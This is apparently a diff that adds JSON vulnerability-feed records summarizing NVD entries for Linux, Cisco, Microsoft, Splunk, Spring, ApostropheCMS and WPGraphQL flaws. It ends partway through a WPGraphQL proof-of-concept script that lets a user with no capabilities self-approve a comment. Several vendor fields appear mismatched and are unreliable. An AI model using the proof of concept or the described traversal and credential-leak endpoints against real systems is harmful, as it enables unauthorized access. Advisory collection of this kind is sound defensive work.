ext4_fill_super+0x3c35/0xad00 fs/ext4/super.c:5706\n get_tree_bdev_flags+0x387/0x620 fs/super.c:1636\n vfs_get_tree+0x93/0x380 fs/super.c:1814\n do_new_mount fs/namespace.c:3553 [inline]\n path_mount+0x6ae/0x1f70 fs/namespace.c:3880\n do_mount fs/namespace.c:3893 [inline]\n __do_sys_mount fs/namespace.c:4103 [inline]\n __se_sys_mount fs/namespace.c:4080 [inline]\n __x64_sys_mount+0x280/0x300 fs/namespace.c:4080\n do_syscall_x64 arch/x86/entry/common.c:52 [inline]\n do_syscall_64+0x64/0x140 arch/x86/entry/common.c:83\n entry_SYSCALL_64_after_hwframe+0x76/0x7e\n\nSince userspace is expected to provide s_mount_opts field to be at most 63\ncharacters long with the ending byte being NUL-term, use a 64-byte buffer\nwhich matches the size of s_mount_opts, so that strscpy_pad() does its job\nproperly.  Return with error if the user still managed to provide a\nnon-NUL-term string here.\n\nFound by Linux Verification Center (linuxtesting.org) with Syzkaller.",
+        "description_llm": "A vulnerability in the Linux kernel's ext4 file system has been resolved. The issue occurs when using strscpy_pad() to copy a non-NUL-term string into a NUL-term string of possibly bigger size.",
+        "id": "CVE-2025-71123",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T18:28:38.503000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-01-14T15:16:02+00:00",
+        "references_count": 6,
+        "score": {
+          "base": 7.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-01-14T15:16:02.547000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/35ddf66c65eff93fff91406756ba273600bf61a3"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/b282b2a9eed848587c1348abdd5d83fa346a2743"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-71128",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Fortinet"
+      },
+      "vulnerability": {
+        "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nerspan: Initialize options_len before referencing options.\n\nThe struct ip_tunnel_info has a flexible array member named\noptions that is protected by a counted_by(options_len)\nattribute.\n\nThe compiler will use this information to enforce runtime bounds\nchecking deployed by FORTIFY_SOURCE string helpers.\n\nAs laid out in the GCC documentation, the counter must be\ninitialized before the first reference to the flexible array\nmember.\n\nAfter scanning through the files that use struct ip_tunnel_info\nand also refer to options or options_len, it appears the normal\ncase is to use the ip_tunnel_info_opts_set() helper.\n\nSaid helper would initialize options_len properly before copying\ndata into options, however in the GRE ERSPAN code a partial\nupdate is done, preventing the use of the helper function.\n\nBefore this change the handling of ERSPAN traffic in GRE tunnels\nwould cause a kernel panic when the kernel is compiled with\nGCC 15+ and having FORTIFY_SOURCE configured:\n\nmemcpy: detected buffer overflow: 4 byte write of buffer size 0\n\nCall Trace:\n <IRQ>\n __fortify_panic+0xd/0xf\n erspan_rcv.cold+0x68/0x83\n ? ip_route_input_slow+0x816/0x9d0\n gre_rcv+0x1b2/0x1c0\n gre_rcv+0x8e/0x100\n ? raw_v4_input+0x2a0/0x2b0\n ip_protocol_deliver_rcu+0x1ea/0x210\n ip_local_deliver_finish+0x86/0x110\n ip_local_deliver+0x65/0x110\n ? ip_rcv_finish_core+0xd6/0x360\n ip_rcv+0x186/0x1a0\n\nReported-at: https://launchpad.net/bugs/2129580",
+        "description_llm": "A vulnerability in the Linux kernel's ERSPAN code allows for a buffer overflow, causing a kernel panic when compiled with GCC 15+ and FORTIFY_SOURCE configured.",
+        "id": "CVE-2025-71128",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T18:51:56.957000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-01-14T15:16:02.547000+00:00",
+        "references_count": 2,
+        "score": {
+          "base": 5.5
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-04T18:16:27.153000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-fmc-rce-NKhnULJh"
+        },
+        {
+          "tags": [
+            "Technical Description"
+          ],
+          "url": "https://aws.amazon.com/blogs/security/amazon-threat-intelligence-teams-identify-interlock-ransomware-campaign-targeting-enterprise-firewalls/"
+        },
+        {
+          "tags": [
+            "US Government Resource"
+          ],
+          "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-20131"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20131",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Cisco Secure Firewall Management Center (FMC) Software"
+          }
+        ],
+        "description": "A vulnerability in the web-based management interface of Cisco Secure Firewall Management Center (FMC) Software could allow an unauthenticated, remote attacker to execute arbitrary Java code as root&nbsp;on an affected device.\r\n\r\nThis vulnerability is due to insecure deserialization of a user-supplied Java byte stream. An attacker could exploit this vulnerability by sending a crafted serialized Java object to the web-based management interface of an affected device. A successful exploit could allow the attacker to execute arbitrary code on the device and elevate privileges to root.\r\nNote: If the FMC management interface does not have public internet access, the attack surface that is associated with this vulnerability is reduced.",
+        "description_llm": "A vulnerability in the web-based management interface of Cisco Secure Firewall Management Center (FMC) Software could allow an unauthenticated, remote attacker to execute arbitrary Java code as root on an affected device. This is due to insecure deserialization of a user-supplied Java byte stream.",
+        "id": "CVE-2026-20131",
+        "known_exploited": true,
+        "last_modified": "2026-03-25T17:39:46.247000+00:00",
+        "poc_available": true,
+        "poc_references": [
+          "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-20131"
+        ],
+        "published": "2026-03-04T18:16:27.153000+00:00",
+        "references_count": 3,
+        "score": {
+          "base": 10.0
+        },
+        "severity": "CRITICAL"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:15.357000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-23669"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-23669",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "RPC Runtime"
+          }
+        ],
+        "description": "Use after free in RPC Runtime allows an authorized attacker to execute code over a network.",
+        "description_llm": "Use after free in RPC Runtime allows an authorized attacker to execute code over a network.",
+        "id": "CVE-2026-23669",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T17:16:30.040000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:15.357000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 8.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:41.903000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-26128"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-26128",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Windows SMB Server"
+          }
+        ],
+        "description": "Improper authentication in Windows SMB Server allows an authorized attacker to elevate privileges locally.",
+        "description_llm": "Improper authentication in Windows SMB Server allows an authorized attacker to elevate privileges locally.",
+        "id": "CVE-2026-26128",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T17:28:18.953000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:41.903000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:42.547000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-26132"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-26132",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Windows Kernel"
+          }
+        ],
+        "description": "Use after free in Windows Kernel allows an authorized attacker to elevate privileges locally.",
+        "description_llm": "A use-after-free vulnerability exists in the Windows Kernel, allowing a local attacker to elevate privileges.",
+        "id": "CVE-2026-26132",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T17:23:00.650000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:42.547000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-11T17:16:56.607000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://advisory.splunk.com/advisories/SVD-2026-0302"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20163",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Splunk Enterprise",
+            "version": "<10.2.0"
+          },
+          {
+            "product": "Splunk Enterprise",
+            "version": "<10.0.4"
+          },
+          {
+            "product": "Splunk Enterprise",
+            "version": "<9.4.9"
+          },
+          {
+            "product": "Splunk Enterprise",
+            "version": "<9.3.10"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "<10.2.2510.5"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "<10.0.2503.12"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "<10.1.2507.16"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "<9.3.2411.124"
+          }
+        ],
+        "description": "In Splunk Enterprise versions below 10.2.0, 10.0.4, 9.4.9, and 9.3.10, and Splunk Cloud Platform versions below 10.2.2510.5, 10.0.2503.12, 10.1.2507.16, and 9.3.2411.124, a user who holds a role that contains the high-privilege capability `edit_cmd` could execute arbitrary shell commands using the `unarchive_cmd` parameter for the `/splunkd/__upload/indexing/preview` REST endpoint.",
+        "description_llm": "A user with a specific role can execute arbitrary shell commands in Splunk Enterprise and Cloud Platform versions below certain thresholds.",
+        "id": "CVE-2026-20163",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T17:10:58.140000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-11T17:16:56.607000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.2
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-11T17:16:56.783000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://advisory.splunk.com/advisories/SVD-2026-0303"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20164",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Splunk Enterprise",
+            "version": "<10.2.0"
+          },
+          {
+            "product": "Splunk Enterprise",
+            "version": "10.0.3"
+          },
+          {
+            "product": "Splunk Enterprise",
+            "version": "9.4.9"
+          },
+          {
+            "product": "Splunk Enterprise",
+            "version": "9.3.10"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "<10.2.2510.5"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "10.1.2507.16"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "10.0.2503.11"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "9.3.2411.123"
+          }
+        ],
+        "description": "In Splunk Enterprise versions below 10.2.0, 10.0.3, 9.4.9, and 9.3.10, and Splunk Cloud Platform versions below 10.2.2510.5, 10.1.2507.16, 10.0.2503.11, and 9.3.2411.123, a low-privileged user that does not hold the \"admin\" or \"power\" Splunk roles could access the `/splunkd/__raw/servicesNS/-/-/configs/conf-passwords` REST API endpoint, which exposes the hashed or plaintext password values that are stored in the passwords.conf configuration file due to improper access control. This vulnerability could allow for the unauthorized disclosure of sensitive credentials.",
+        "description_llm": "A low-privileged user can access a REST API endpoint, exposing hashed or plaintext password values.",
+        "id": "CVE-2026-20164",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T17:13:12.757000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-11T17:16:56.783000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 6.5
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-11T17:16:56.943000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://advisory.splunk.com/advisories/SVD-2026-0304"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20165",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Splunk Enterprise",
+            "version": "<10.2.1"
+          },
+          {
+            "product": "Splunk Enterprise",
+            "version": "<10.0.4"
+          },
+          {
+            "product": "Splunk Enterprise",
+            "version": "<9.4.9"
+          },
+          {
+            "product": "Splunk Enterprise",
+            "version": "<9.3.10"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "<10.2.2510.7"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "<10.1.2507.17"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "<10.0.2503.12"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "<9.3.2411.124"
+          }
+        ],
+        "description": "In Splunk Enterprise versions below 10.2.1, 10.0.4, 9.4.9, and 9.3.10, and Splunk Cloud Platform versions below 10.2.2510.7, 10.1.2507.17, 10.0.2503.12, and 9.3.2411.124, a low-privileged user that does not hold the \"admin\" or \"power\" Splunk roles could retrieve sensitive information by inspecting the job's search log due to improper access control in the MongoClient logging channel.",
+        "description_llm": "A low-privileged user can retrieve sensitive information by inspecting the job's search log due to improper access control in the MongoClient logging channel.",
+        "id": "CVE-2026-20165",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T17:55:15.997000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-11T17:16:56.943000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 6.3
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-11T17:16:57.130000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://advisory.splunk.com/advisories/SVD-2026-0305"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20166",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Splunk Enterprise",
+            "version": "<9.4.9"
+          },
+          {
+            "product": "Splunk Enterprise",
+            "version": "<10.0.4"
+          },
+          {
+            "product": "Splunk Enterprise",
+            "version": "<10.2.1"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "<10.0.2503.12"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "<10.1.2507.16"
+          },
+          {
+            "product": "Splunk Cloud Platform",
+            "version": "<10.2.2510.5"
+          }
+        ],
+        "description": "In Splunk Enterprise versions below 10.2.1 and 10.0.4, and Splunk Cloud Platform versions below 10.2.2510.5, 10.1.2507.16, and 10.0.2503.12, a low-privileged user that does not hold the \"admin\" or \"power\" Splunk roles could retrieve the Observability Cloud API access token through the Discover Splunk Observability Cloud app due to improper access control. \n\nThis vulnerability does not affect Splunk Enterprise versions below 9.4.9 and 9.3.10 because the Discover Splunk Observability Cloud app does not come with Splunk Enterprise.",
+        "description_llm": "A low-privileged user can retrieve the Observability Cloud API access token due to improper access control in certain versions of Splunk Enterprise and Splunk Cloud Platform.",
+        "id": "CVE-2026-20166",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T19:55:36.203000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-11T17:16:57.130000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 5.4
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-18T23:17:29.543000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Exploit",
+            "Vendor Advisory"
+          ],
+          "url": "https://github.com/apostrophecms/apostrophe/security/advisories/GHSA-mwxc-m426-3f78"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-32731",
+        "verified": true
+      },
+      "vendor": {
+        "name": "canonical"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "@apostrophecms/import-export",
+            "version": "<=3.5.2"
+          }
+        ],
+        "description": "ApostropheCMS is an open-source content management framework. Prior to version 3.5.3 of `@apostrophecms/import-export`,\nThe `extract()` function in `gzip.js` constructs file-write paths using `fs.createWriteStream(path.join(exportPath, header.name))`. `path.join()` does not resolve or sanitise traversal segments such as `../`. It concatenates them as-is, meaning a tar entry named `../../evil.js` resolves to a path outside the intended extraction directory. No canonical-path check is performed before the write stream is opened. This is a textbook Zip Slip vulnerability. Any user who has been granted the Global Content Modify permission \u2014 a role routinely assigned to content editors and site managers \u2014 can upload a crafted `.tar.gz` file through the standard CMS import UI and write attacker-controlled content to any path the Node.js process can reach on the host filesystem. Version 3.5.3 of `@apostrophecms/import-export` fixes the issue.",
+        "description_llm": "ApostropheCMS is vulnerable to a Zip Slip vulnerability in prior versions of @apostrophecms/import-export, allowing attackers to write content to any path on the host filesystem.",
+        "id": "CVE-2026-32731",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T21:31:54.240000+00:00",
+        "poc_available": true,
+        "poc_references": [
+          "https://github.com/apostrophecms/apostrophe/security/advisories/GHSA-mwxc-m426-3f78"
+        ],
+        "published": "2026-03-18T23:17:29.543000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 9.9
+        },
+        "severity": "CRITICAL"
+      }
+    },
+    {
+      "@timestamp": "2026-03-19T21:17:00.077000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-24299"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-24299",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "M365 Copilot"
+          }
+        ],
+        "description": "Improper neutralization of special elements used in a command ('command injection') in M365 Copilot allows an unauthorized attacker to disclose information over a network.",
+        "description_llm": "Improper neutralization of special elements used in a command ('command injection') in M365 Copilot allows an unauthorized attacker to disclose information over a network.",
+        "id": "CVE-2026-24299",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T17:19:45.103000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-19T21:17:00.077000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 5.3
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-19T21:17:08.050000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-26137"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-26137",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Business Chat"
+          }
+        ],
+        "description": "Server-side request forgery (ssrf) in Microsoft 365 Copilot's Business Chat allows an authorized attacker to elevate privileges over a network.",
+        "description_llm": "Server-side request forgery vulnerability in Microsoft 365 Copilot's Business Chat allows an authorized attacker to elevate privileges over a network.",
+        "id": "CVE-2026-26137",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T17:18:22.477000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-19T21:17:08.050000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 9.9
+        },
+        "severity": "CRITICAL"
+      }
+    },
+    {
+      "@timestamp": "2026-03-19T21:17:08.217000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-26138"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-26138",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Purview"
+          }
+        ],
+        "description": "Server-side request forgery (ssrf) in Microsoft Purview allows an unauthorized attacker to elevate privileges over a network.",
+        "description_llm": "Server-side request forgery (ssrf) in Microsoft Purview allows an unauthorized attacker to elevate privileges over a network.",
+        "id": "CVE-2026-26138",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T17:15:19.500000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-19T21:17:08.217000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 8.6
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-19T21:17:08.377000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-26139"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-26139",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Purview"
+          }
+        ],
+        "description": "Server-side request forgery (ssrf) in Microsoft Purview allows an unauthorized attacker to elevate privileges over a network.",
+        "description_llm": "Server-side request forgery (ssrf) in Microsoft Purview allows an unauthorized attacker to elevate privileges over a network.",
+        "id": "CVE-2026-26139",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T17:14:00.070000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-19T21:17:08.377000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 8.6
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-23T19:16:39.040000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://support.pega.com/support-doc/pega-security-advisory-p25-vulnerability-remediation-note"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-0898",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Pega Robot Studio",
+            "version": "22.1"
+          },
+          {
+            "product": "Pega Robot Studio",
+            "version": "R25"
+          }
+        ],
+        "description": "An arbitrary file-write vulnerability in Pega Browser Extension (PBE) affects Pega Robot Studio developers who are automating Google Chrome and Microsoft Edge using either version 22.1 or R25. This vulnerability does not affect Robot Runtime users. A bad actor could create a website that includes malicious code. The vulnerability may be exploited if a Pega Robot Studio developer is deceived into visiting this website during interrogation mode in Robot Studio.",
+        "description_llm": "An arbitrary file-write vulnerability in Pega Browser Extension (PBE) affects Pega Robot Studio developers who are automating Google Chrome and Microsoft Edge using either version 22.1 or R25.",
+        "id": "CVE-2026-0898",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T15:54:09.400000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-23T19:16:39.040000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": null
+        },
+        "severity": null
+      }
+    },
+    {
+      "@timestamp": "2026-03-24T01:17:00.910000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://spring.io/security/cve-2026-22739"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-22739",
+        "verified": true
+      },
+      "vendor": {
+        "name": "VMware"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Spring Cloud",
+            "version": "3.1.X before 3.1.13"
+          },
+          {
+            "product": "Spring Cloud",
+            "version": "4.1.X before 4.1.9"
+          },
+          {
+            "product": "Spring Cloud",
+            "version": "4.2.X before 4.2.3"
+          },
+          {
+            "product": "Spring Cloud",
+            "version": "4.3.X before 4.3.2"
+          },
+          {
+            "product": "Spring Cloud",
+            "version": "5.0.X before 5.0.2"
+          }
+        ],
+        "description": "Vulnerability in Spring Cloud when substituting the profile parameter from a request made to the Spring Cloud Config Server configured to the native file system as a backend, because it was possible to access files outside of the configured search directories.This issue affects Spring Cloud: from 3.1.X before 3.1.13, from 4.1.X before 4.1.9, from 4.2.X before 4.2.3, from 4.3.X before 4.3.2, from 5.0.X before 5.0.2.",
+        "description_llm": "Vulnerability in Spring Cloud when substituting the profile parameter from a request made to the Spring Cloud Config Server configured to the native file system as a backend, because it was possible to access files outside of the configured search directories.",
+        "id": "CVE-2026-22739",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T15:53:48.067000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-24T01:17:00.910000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 8.6
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-24T01:17:01.677000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://github.com/wp-graphql/wp-graphql/releases/tag/wp-graphql%2Fv2.10.0"
+        },
+        {
+          "tags": [],
+          "url": "https://github.com/wp-graphql/wp-graphql/security/advisories/GHSA-9hc3-mh5h-4fgh"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-33290",
+        "verified": true
+      },
+      "vendor": {
+        "name": "docker"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "WPGraphQL",
+            "version": "<=2.10.0"
+          }
+        ],
+        "description": "WPGraphQL provides a GraphQL API for WordPress sites. Prior to version 2.10.0, an authorization flaw in updateComment allows an authenticated low-privileged user (including a custom role with zero capabilities) to change moderation status of their own comment (for example to APPROVE) without the moderate_comments capability. This can bypass moderation workflows and let untrusted users self-approve content. Version 2.10.0 contains a patch.\n\n### Details\n\nIn WPGraphQL 2.9.1 (tested), authorization for updateComment is owner-based, not field-based:\n\n- plugins/wp-graphql/src/Mutation/CommentUpdate.php:92 allows moderators.\n- plugins/wp-graphql/src/Mutation/CommentUpdate.php:99:99 also allows the comment owner, even if they lack moderation capability.\n- plugins/wp-graphql/src/Data/CommentMutation.php:94:94 maps GraphQL input status directly to WordPress comment_approved.\n- plugins/wp-graphql/src/Mutation/CommentUpdate.php:120:120 persists that value via wp_update_comment.\n- plugins/wp-graphql/src/Type/Enum/CommentStatusEnum.php:22:22 exposes moderation states (APPROVE, HOLD, SPAM, TRASH).\n\nThis means a non-moderator owner can submit status during update and transition moderation state.\n\n### PoC\n\nTested in local wp-env (Docker) with WPGraphQL 2.9.1.\n\n1. Start environment:\n\n  npm install\n  npm run wp-env start\n\n2. Run this PoC:\n\n```\n  npm run wp-env run cli -- wp eval '\n  add_role(\"no_caps\",\"No Caps\",[]);\n  $user_id = username_exists(\"poc_nocaps\");\n  if ( ! $user_id ) {\n    $user_id = wp_create_user(\"poc_nocaps\",\"Passw0rd!\",\"poc_nocaps@example.com\");\n  }\n  $user = get_user_by(\"id\",$user_id);\n  $user->set_role(\"no_caps\");\n\n  $post_id = wp_insert_post([\n    \"post_title\" => \"PoC post\",\n    \"post_status\" => \"publish\",\n    \"post_type\" => \"post\",\n    \"comment_status\" => \"open\",\n  ]);\n\n  $comment_id = wp_insert_comment([\n    \"comment_post_ID\" => $post_id,\n    \"comment_content\" => \"pending comment\",\n    \"user_id\" => $user_id,\n    \"comment_author\" => $user->display_name,\n    \"comment_author_email\" => $user->user_email,\n    \"comment_approved\" => \"0\",\n  ]);\n\n  wp_set_current_user($user_id);\n\n  $result = graphql([\n    \"query\" => \"mutation U(\\$id:ID!){ updateComment(input:{id:\\$id,status:APPROVE}){ success comment{ databaseId status } } }\",\n    \"variables\" => [ \"id\" => (string)$comment_id ],\n  ]);\n\n  echo wp_json_encode([\n    \"role_caps\" => 